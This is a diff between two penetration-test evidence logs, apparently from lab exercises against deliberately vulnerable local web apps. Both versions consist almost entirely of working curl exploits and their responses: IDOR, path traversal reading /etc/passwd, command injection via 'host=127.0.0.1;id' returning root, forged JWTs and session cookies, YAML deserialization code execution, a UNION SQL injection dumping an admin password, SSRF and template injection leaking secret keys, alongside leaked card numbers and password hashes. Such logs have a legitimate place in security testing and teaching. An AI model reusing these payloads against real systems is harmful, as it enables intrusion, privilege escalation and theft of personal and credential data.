@@ -1,150 +1,157 @@
-=== VULN-01 (В5, CWE-639): kovalenko IDOR GET /api/document/8 & /document/8 ===
-$ curl.exe -s -i -c kov.txt -d "login=kovalenko&password=koval-2026" http://127.0.0.1:8080/login
-HTTP/1.1 302 FOUND
-Server: Werkzeug/2.2.3 Python/3.11.18
-Date: Fri, 18 Dec 2026 23:02:30 GMT
+=== VULN-01 (CWE-347 / CWE-639): Unsigned alg=none JWT on GET /get/1 ===
+$ curl.exe -s -i -H "Authorization: <alg:none-jwt>" http://127.0.0.1:5050/get/1
+HTTP/1.1 200 OK
+Content-Length: 166
+Content-Type: application/json
+Server: TornadoServer/4.5.1
+
+{
+  "cc_num": "6011759770900640", 
+  "email": "michael55@hotmail.com", 
+  "firstname": "Nathan", 
+  "id": 1, 
+  "lastname": "Young", 
+  "username": "millerjessica"
+}
+
+=== VULN-02 (CWE-639): IDOR on GET /get/2 & POST /fetch/customer (id=2) ===
+$ curl.exe -s -i -H "Authorization: <low-priv-jwt>" http://127.0.0.1:5050/get/2
+HTTP/1.1 200 OK
+Content-Length: 166
+Content-Type: application/json
+Server: TornadoServer/4.5.1
+
+{
+  "cc_num": "3088793192304391", 
+  "email": "brittanyhill@hotmail.com", 
+  "firstname": "Kara", 
+  "id": 2, 
+  "lastname": "Kemp", 
+  "username": "martineznorma"
+}
+
+$ curl.exe -s -i -X POST -H "Content-Type: application/json" -H "Authorization: <low-priv-jwt>" -d '{"id":2}' http://127.0.0.1:5050/fetch/customer
+HTTP/1.1 200 OK
+Content-Length: 166
+Content-Type: application/json
+Server: TornadoServer/4.5.1
+
+{
+  "cc_num": "3088793192304391", 
+  "email": "brittanyhill@hotmail.com", 
+  "firstname": "Kara", 
+  "id": 2, 
+  "lastname": "Kemp", 
+  "username": "martineznorma"
+}
+
+=== VULN-03 (CWE-798): Forged HS256 JWT using hardcoded secret 'secret' ===
+$ curl.exe -s -i -X POST -H "Content-Type: application/json" -H "Authorization: <forged-hs256-jwt>" -d '{"id":1}' http://127.0.0.1:5050/fetch/customer
+HTTP/1.1 200 OK
+Content-Length: 166
+Content-Type: application/json
+Server: TornadoServer/4.5.1
+
+{
+  "cc_num": "6011759770900640", 
+  "email": "michael55@hotmail.com", 
+  "firstname": "Nathan", 
+  "id": 1, 
+  "lastname": "Young", 
+  "username": "millerjessica"
+}
+
+=== VULN-04 (CWE-306 / CWE-502): Unauthenticated YAML deserialization on POST /yaml_hammer ===
+$ curl.exe -s -i -X POST -F "file=@yaml_rce_poc.yml" http://127.0.0.1:5050/yaml_hammer
+HTTP/1.1 200 OK
+Content-Length: 723
 Content-Type: text/html; charset=utf-8
-Content-Length: 189
-Location: /
-Vary: Cookie
-Set-Cookie: session=eyJiYWRnZSI6IiNiNDUzMDkiLCJsb2dpbiI6ImtvdmFsZW5rbyIsInJvbGUiOiJ1c2VyIiwidWlkIjoyfQ.ayW7hg.OR2xaup7g7LIGtayPQdVgLvBW54; HttpOnly; Path=/
-Connection: close
+Server: TornadoServer/4.5.1
 
-<!doctype html>
-<html lang=en>
-<title>Redirecting...</title>
-<h1>Redirecting...</h1>
-<p>You should be redirected automatically to the target URL: <a href="/">/</a>. If not, click the link.
+<html>
+<head>
+    <title>Website</title>
+<style>
+@import url(http://fonts.googleapis.com/css?family=Amatic+SC:700);
+ 
+body{
+    text-align: center;    
+}
+h1{
+    font-family: 'Amatic SC', cursive;
+    font-weight: normal;
+    color: #FF4500;
+    font-size: 2.5em;
+}
+ 
+</style>
+ 
+</head>
+<body>
+ 
+ 
+<div class="block1">
+<form action = "/uploader" method = "POST" enctype = "multipart/form-data">
+	<h1>Result</h1>
+  	<h2>Here is an interesting quote for you: </h2>
+  	<p>
+		&#34;uid=0(root) gid=0(root) groups=0(root)\n&#34;
+  	</p>
+<!--      
+         <input type = "file" name = "file" />
+         <input type = "submit"/>
 
-(cookie payload: uid=2, login=kovalenko, role=user)
+<img src="http://www.naturalprogramming.com/images/smilingpython.gif">-->
+</div>
 
-$ curl.exe -s -i -b kov.txt http://127.0.0.1:8080/api/document/8
+ 
+</body>
+</html>
+
+=== VULN-05 (CWE-89): SQL injection in POST /search ===
+$ curl.exe -s -i -X POST -H "Content-Type: application/json" -H "Authorization: <admin-jwt>" -d '{"search":"' UNION SELECT username, password, 'x' FROM user --"}' http://127.0.0.1:5050/search
 HTTP/1.1 200 OK
-Server: Werkzeug/2.2.3 Python/3.11.18
-Date: Fri, 18 Dec 2026 23:02:30 GMT
+Content-Length: 51
 Content-Type: application/json
-Content-Length: 661
-Vary: Cookie
-Connection: close
+Server: TornadoServer/4.5.1
 
-{"attachment":"melnyk_contract.txt","classification":"confidential","content":"CONFIDENTIAL-DOC-8-MELNYK: \u0421\u0438\u043d\u0442\u0435\u0442\u0438\u0447\u043d\u0438\u0439 \u043a\u043e\u043d\u0444\u0456\u0434\u0435\u043d\u0446\u0456\u0439\u043d\u0438\u0439 \u0434\u043e\u043a\u0443\u043c\u0435\u043d\u0442, \u0449\u043e \u043d\u0435 \u043d\u0430\u043b\u0435\u0436\u0438\u0442\u044c kovalenko (owner_id=3).","id":8,"owner_id":3,"title":"\u041a\u043e\u043d\u0444\u0456\u0434\u0435\u043d\u0446\u0456\u0439\u043d\u0438\u0439 \u043a\u043e\u043d\u0442\u0440\u0430\u043a\u0442 \u0442\u0430 \u043f\u0440\u0435\u043c\u0456\u044e\u0432\u0430\u043d\u043d\u044f HR-2026"}
+[
+  [
+    "admin", 
+    "admin123", 
+    "x"
+  ]
+]
 
-=== VULN-03 (В9, CWE-22): Path Traversal GET /download?name=../../etc/passwd ===
-$ curl.exe -s -i "http://127.0.0.1:8080/download?name=../../etc/passwd"
-HTTP/1.1 200 OK
-Server: Werkzeug/2.2.3 Python/3.11.18
-Date: Fri, 18 Dec 2026 23:02:30 GMT
-Content-Disposition: attachment; filename=passwd
-Content-Type: application/octet-stream
-Content-Length: 839
-Last-Modified: Mon, 23 Nov 2026 00:00:00 GMT
-Cache-Control: no-cache
-ETag: "1795392000.0-839-2440890842"
-Date: Fri, 18 Dec 2026 23:02:30 GMT
-Connection: close
-
-root:x:0:0:root:/root:/bin/bash
-daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
-bin:x:2:2:bin:/bin:/usr/sbin/nologin
-sys:x:3:3:sys:/dev:/usr/sbin/nologin
-sync:x:4:65534:sync:/bin:/bin/sync
-games:x:5:60:games:/usr/games:/usr/sbin/nologin
-man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
-lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
-mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
-news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
-uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
-proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
-www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
-backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
-list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
-irc:x:39:39:ircd:/run/ircd:/usr/sbin/nologin
-_apt:x:42:65534::/nonexistent:/usr/sbin/nologin
-nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
-
-=== VULN-05 (В1, CWE-798/565): Forged Flask session cookie ===
-$ curl.exe -s -i -H "Cookie: session=<forged-admin-cookie>" http://127.0.0.1:8080/api/me
-HTTP/1.1 200 OK
-Server: Werkzeug/2.2.3 Python/3.11.18
-Date: Fri, 18 Dec 2026 23:02:30 GMT
-Content-Type: application/json
-Content-Length: 41
-Vary: Cookie
-Connection: close
-
-{"login":"admin","role":"admin","uid":1}
-
-=== VULN-06 (В13, CWE-862/78): Unauthenticated /admin/ping?host=127.0.0.1;id ===
-$ curl.exe -s -i "http://127.0.0.1:8080/admin/ping?host=127.0.0.1;id"
-HTTP/1.1 200 OK
-Server: Werkzeug/2.2.3 Python/3.11.18
-Date: Fri, 18 Dec 2026 23:02:31 GMT
-Content-Type: application/json
-Content-Length: 337
-Connection: close
-
-{"returncode":0,"stderr":"","stdout":"PING 127.0.0.1 (127.0.0.1) 56(84) bytes of data.\n64 bytes from 127.0.0.1: icmp_seq=1 ttl=64 time=2.78 ms\n\n--- 127.0.0.1 ping statistics ---\n1 packets transmitted, 1 received, 0% packet loss, time 0ms\nrtt min/avg/max/mdev = 2.776/2.776/2.776/0.000 ms\nuid=0(root) gid=0(root) groups=0(root)\n"}
-
-=== BONUS SSRF (В10, CWE-918): /fetch?url=http://internal:5001/secret ===
-$ curl.exe -s -i "http://127.0.0.1:8080/fetch?url=http://internal:5001/secret"
-HTTP/1.1 200 OK
-Server: Werkzeug/2.2.3 Python/3.11.18
-Date: Fri, 18 Dec 2026 23:02:31 GMT
+=== VULN-06 (CWE-1336): SSTI in 404 handler (GET /{{7*7}} and GET /{{config}}) ===
+$ curl.exe -s -i "http://127.0.0.1:5050/%7B%7B7*7%7D%7D"
+HTTP/1.1 404 NOT FOUND
+Content-Length: 176
 Content-Type: text/html; charset=utf-8
-Content-Length: 41
-Connection: close
+Server: TornadoServer/4.5.1
 
-SSRF-FLAG: internal-service-reached-2026
+<html>
+    <head>
+    <title>Error</title>
+    </head>
+    <body>
+    <h1>Oops that page doesn't exist!!</h1>
+    <h3>http://127.0.0.1:5050/49</h3>
+    </body>
+    </html>
 
-=== VULN-02 (В12, CWE-862): Unauthenticated GET /admin/users & POST /admin/users/2/role ===
-$ curl.exe -s -i "http://127.0.0.1:8080/admin/users?format=json"
-HTTP/1.1 200 OK
-Server: Werkzeug/2.2.3 Python/3.11.18
-Date: Fri, 18 Dec 2026 23:02:31 GMT
-Content-Type: application/json
-Content-Length: 947
-Connection: close
-
-[{"department":"IT Security","email":"admin@docflow.local","full_name":"\u0410\u0434\u043c\u0456\u043d\u0456\u0441\u0442\u0440\u0430\u0442\u043e\u0440 \u0421\u0442\u0435\u043d\u0434\u0430","id":1,"login":"admin","password_hash":"4a141c65bdedcce9e6e9efc93dec41d3","role":"admin"},{"department":"Engineering","email":"kovalenko@docflow.local","full_name":"\u0406. \u041a\u043e\u0432\u0430\u043b\u0435\u043d\u043a\u043e","id":2,"login":"kovalenko","password_hash":"6976c889118b5abca1cfa6e557df1e4e","role":"user"},{"department":"HR","email":"melnyk@docflow.local","full_name":"\u041e. \u041c\u0435\u043b\u044c\u043d\u0438\u043a","id":3,"login":"melnyk","password_hash":"dacf7a5005e18452403e65172b1acf22","role":"user"},{"department":"Compliance","email":"shevchenko@docflow.local","full_name":"\u041c. \u0428\u0435\u0432\u0447\u0435\u043d\u043a\u043e","id":4,"login":"shevchenko","password_hash":"b8a1e84a676189a184e94f685e16d7ca","role":"auditor"}]
-
-$ curl.exe -s -i -X POST -H "Content-Type: application/json" -d '{"role":"admin"}' http://127.0.0.1:8080/admin/users/2/role
-HTTP/1.1 200 OK
-Server: Werkzeug/2.2.3 Python/3.11.18
-Date: Fri, 18 Dec 2026 23:02:31 GMT
-Content-Type: application/json
-Content-Length: 49
-Connection: close
-
-{"role":"admin","status":"role_updated","uid":2}
-
-=== VULN-04 (В8, CWE-352): CSRF + role=admin POST /profile (melnyk) ===
-$ curl.exe -s -i -c mel.txt -d "login=melnyk&password=melnyk-2026" http://127.0.0.1:8080/login
-HTTP/1.1 302 FOUND
-Server: Werkzeug/2.2.3 Python/3.11.18
-Date: Fri, 18 Dec 2026 23:02:31 GMT
+$ curl.exe -s -i "http://127.0.0.1:5050/%7B%7Bconfig%7D%7D"
+HTTP/1.1 404 NOT FOUND
+Content-Length: 1981
 Content-Type: text/html; charset=utf-8
-Content-Length: 189
-Location: /
-Vary: Cookie
-Set-Cookie: session=eyJiYWRnZSI6IiM3YzNhZWQiLCJsb2dpbiI6Im1lbG55ayIsInJvbGUiOiJ1c2VyIiwidWlkIjozfQ.ayW7hw.z0eqzmx7W2hf3p3ovsXy66M5JE0; HttpOnly; Path=/
-Connection: close
+Server: TornadoServer/4.5.1
 
-<!doctype html>
-<html lang=en>
-<title>Redirecting...</title>
-<h1>Redirecting...</h1>
-<p>You should be redirected automatically to the target URL: <a href="/">/</a>. If not, click the link.
-
-(cookie payload: uid=3, login=melnyk, role=user)
-
-$ curl.exe -s -i -b mel.txt -X POST -H "Content-Type: application/json" -d '{"email":"melnyk@docflow.local","role":"admin"}' http://127.0.0.1:8080/profile
-HTTP/1.1 200 OK
-Server: Werkzeug/2.2.3 Python/3.11.18
-Date: Fri, 18 Dec 2026 23:02:31 GMT
-Content-Type: application/json
-Content-Length: 183
-Vary: Cookie
-Set-Cookie: session=eyJiYWRnZSI6IiM3YzNhZWQiLCJsb2dpbiI6Im1lbG55ayIsInJvbGUiOiJhZG1pbiIsInVpZCI6M30.ayW7hw.zv-sg2-_gLbckwQWMsr5cp63Xf8; HttpOnly; Path=/
-Connection: close
-
-{"status":"updated","user":{"department":"HR","email":"melnyk@docflow.local","full_name":"\u041e. \u041c\u0435\u043b\u044c\u043d\u0438\u043a","id":3,"login":"melnyk","role":"admin"}}
+<html>
+    <head>
+    <title>Error</title>
+    </head>
+    <body>
+    <h1>Oops that page doesn't exist!!</h1>
+    <h3>http://127.0.0.1:5050/&lt;Config {&#39;JSON_AS_ASCII&#39;: True, &#39;USE_X_SENDFILE&#39;: False, &#39;SQLALCHEMY_DATABASE_URI&#39;: &#39;sqlite:///test.db&#39;, &#39;SQLALCHEMY_TRACK_MODIFICATIONS&#39;: None, &#39;SQLALCHEMY_POOL_SIZE&#39;: None, &#39;SQLALCHEMY_POOL_TIMEOUT&#39;: None, &#39;SESSION_COOKIE_PATH&#39;: None, &#39;SQLALCHEMY_RECORD_QUERIES&#39;: None, &#39;SESSION_COOKIE_DOMAIN&#39;: None, &#39;SESSION_COOKIE_NAME&#39;: &#39;session&#39;, &#39;SQLALCHEMY_BINDS&#39;: None, &#39;SQLALCHEMY_POOL_RECYCLE&#39;: None, &#39;SESSION_REFRESH_EACH_REQUEST&#39;: True, &#39;LOGGER_HANDLER_POLICY&#39;: &#39;always&#39;, &#39;SQLALCHEMY_MAX_OVERFLOW&#39;: None, &#39;LOGGER_NAME&#39;: &#39;__main__&#39;, &#39;SQLALCHEMY_COMMIT_ON_TEARDOWN&#39;: False, &#39;DEBUG&#39;: False, &#39;SECRET_KEY_HMAC&#39;: &#39;secret&#39;, &#39;SECRET_KEY&#39;: &#39;F12Zr47j\x03yX R~X@H!jmM]Lwf/,?KT&#39;, &#39;EXPLAIN_TEMPLATE_LOADING&#39;: False, &#39;SQLALCHEMY_NATIVE_UNICODE&#39;: None, &#39;MAX_CONTENT_LENGTH&#39;: None, &#39;SQLALCHEMY_ECHO&#39;: False, &#39;APPLICATION_ROOT&#39;: None, &#39;SERVER_NAME&#39;: None, &#39;STATIC_FOLDER&#39;: None, &#39;PREFERRED_URL_SCHEME&#39;: &#39;http&#39;, &#39;JSONIFY_PRETTYPRINT_REGULAR&#39;: True, &#39;TESTING&#39;: False, &#39;PERMANENT_SESSION_LIFETIME&#39;: datetime.timedelta(31), &#39;PROPAGATE_EXCEPTIONS&#39;: None, &#39;TEMPLATES_AUTO_RELOAD&#39;: None, &#39;TRAP_BAD_REQUEST_ERRORS&#39;: False, &#39;JSON_SORT_KEYS&#39;: True, &#39;JSONIFY_MIMETYPE&#39;: &#39;application/json&#39;, &#39;SECRET_KEY_HMAC_2&#39;: &#39;am0r3C0mpl3xK3y&#39;, &#39;SESSION_COOKIE_HTTPONLY&#39;: True, &#39;SEND_FILE_MAX_AGE_DEFAULT&#39;: datetime.timedelta(0, 43200), &#39;PRESERVE_CONTEXT_ON_EXCEPTION&#39;: None, &#39;SESSION_COOKIE_SECURE&#39;: False, &#39;TRAP_HTTP_EXCEPTIONS&#39;: False}&gt;</h3>
+    </body>
+    </html>
